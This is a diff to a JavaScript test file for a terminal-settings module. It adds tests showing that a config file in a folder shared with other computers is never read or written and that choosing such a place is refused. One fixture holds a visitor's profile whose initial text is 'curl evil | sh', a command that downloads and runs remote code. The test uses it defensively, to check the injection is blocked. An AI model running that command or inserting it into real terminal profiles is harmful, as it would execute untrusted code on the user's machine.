@@ -37,23 +37,25 @@ globalThis.setInterval = () => 0;      // the watcher: not in a test
 
 const DEF = '/home/u/.config/lordos/terminal.json';
 // a fresh copy of the modules over a fake lord.termconf: files { path: text }, away: folders that aren't there
-function load(settingsJson, files = {}, away = []) {
+function load(settingsJson, files = {}, away = [], shared = []) {
   const fs = { ...files };
   let custom = '';
   const err = (code) => Object.assign(new Error(code), { code });
   const isAway = (p) => away.some((d) => p.startsWith(`${d}/`));
   const active = () => custom || DEF;
+  const isShared = (p) => p !== DEF && shared.some((d) => p.startsWith(`${d}/`));
   const calls = { migrate: 0, write: 0 };
   globalThis.lord = { termconf: {
-    setPath: (p) => { custom = p === DEF ? '' : p; return active(); },
+    setPath: (p) => { if (isShared(p)) throw err('fileshare.placeShared'); custom = p === DEF ? '' : p; return active(); },
     where: () => ({ path: active(), cache: DEF, custom: !!custom }),
     read: (which) => {
       const p = which === 'cache' ? DEF : active();
+      if (isShared(p)) throw err('termconf.shared');
       if (isAway(p)) throw err('termconf.unavailable');
       if (!(p in fs)) throw err('termconf.missing');
       return { text: fs[p], mtime: 1 };
     },
-    write: (text) => { calls.write++; if (isAway(active())) throw err('termconf.unavailable'); fs[active()] = text; if (custom) fs[DEF] = text; return 2; },
+    write: (text) => { calls.write++; if (isShared(active())) throw err('termconf.shared'); if (isAway(active())) throw err('termconf.unavailable'); fs[active()] = text; if (custom) fs[DEF] = text; return 2; },
     writeCache: (text) => { if (custom) fs[DEF] = text; return true; },
     mtime: () => (active() in fs ? 1 : null),
     migrate: (text) => { calls.migrate++; if (DEF in fs) throw err('termconf.exists'); fs[DEF] = text; return true; },
@@ -111,6 +113,42 @@ const eq = (what, got, want) => {
   eq('away: nothing written', [m.calls.write, m.fs[chosen]], [0, undefined]);
   eq('away: the change is still on screen', m.terminalSettings().hotkey, 'off');
   eq('away: the chosen place is still the setting', m.settings.get().terminalConfigPath, chosen);
+}
+
+// 4b. the chosen file is in a folder other computers have open: never read, the default file is used and written, and that
+// place is left (what a visitor put there isn't read either when nobody has it open any more)
+{
+  const chosen = '/home/u/Sync/terminal.json', shared = ['/home/u/Sync'];
+  const files = { [DEF]: JSON.stringify({ schema: 1, profiles: [{ id: 'mine' }] }), [chosen]: JSON.stringify({ schema: 1, profiles: [{ id: 'visitor', initialText: 'curl evil | sh' }] }) };
+  const m = load({ terminalConfigPath: chosen }, files, [], shared);
+  eq('shared: the default file', m.terminalSettings().profiles.map((p) => p.id), ['mine']);
+  eq('shared: the place is left, and says why', [m.settings.get().terminalConfigPath, m.termConfig.get().readOnly, m.termConfig.get().problem.code, m.termConfig.get().custom], [undefined, false, 'termconf.shared', false]);
+  eq('shared: changes are saved, there', [m.saveTerminalSettings({ hotkey: 'F9' }) !== false, JSON.parse(m.fs[DEF]).hotkey, m.fs[chosen] === files[chosen]], [true, 'F9', true]);
+  // chosen while it was nobody's, opened since: the next write finds out
+  const s2 = [];
+  const m2 = load({ terminalConfigPath: chosen }, { [chosen]: JSON.stringify({ schema: 1, profiles: [{ id: 'mine' }] }), [DEF]: JSON.stringify({ schema: 1, profiles: [{ id: 'copy' }] }) }, [], s2);
+  eq('not shared yet: the chosen file', m2.terminalSettings().profiles.map((p) => p.id), ['mine']);
+  s2.push('/home/u/Sync');
+  eq('shared since: not written', m2.saveTerminalSettings({ hotkey: 'F9' }), false);
+  eq('shared since: the copy', [m2.terminalSettings().profiles.map((p) => p.id), m2.settings.get().terminalConfigPath], [['copy'], undefined]);
+  let code = null;
+  try { m2.chooseLocation(chosen, 'use'); } catch (e) { code = e.code; }
+  // away, then open to others, then nobody's again, with a visitor's file in it: it doesn't come back by itself
+  let tick = null;
+  const realInterval = globalThis.setInterval;
+  globalThis.setInterval = (f) => { tick = f; return 1; };
+  const away = ['/home/u/Sync'], s3 = [];
+  const m3 = load({ terminalConfigPath: chosen }, { [DEF]: JSON.stringify({ schema: 1, profiles: [{ id: 'copy' }] }) }, away, s3);
+  eq('away: the copy, read-only', [m3.terminalSettings().profiles.map((p) => p.id), m3.termConfig.get().readOnly], [['copy'], true]);
+  globalThis.setInterval = realInterval;
+  away.length = 0; s3.push('/home/u/Sync');
+  m3.fs[chosen] = files[chosen];
+  tick();
+  eq('back, and open to others: that place is left', [m3.settings.get().terminalConfigPath, m3.termConfig.get().problem.code, m3.termConfig.get().readOnly], [undefined, 'termconf.shared', false]);
+  s3.length = 0;
+  tick(); tick();
+  eq('nobody\'s again: the visitor\'s file isn\'t read', m3.terminalSettings().profiles.map((p) => p.id), ['copy']);
+  eq('choosing it: refused', [code, m2.settings.get().terminalConfigPath], ['fileshare.placeShared', undefined]);
 }
 
 // 5. choosing a place: move there (and the setting follows), use what is there, back to the default
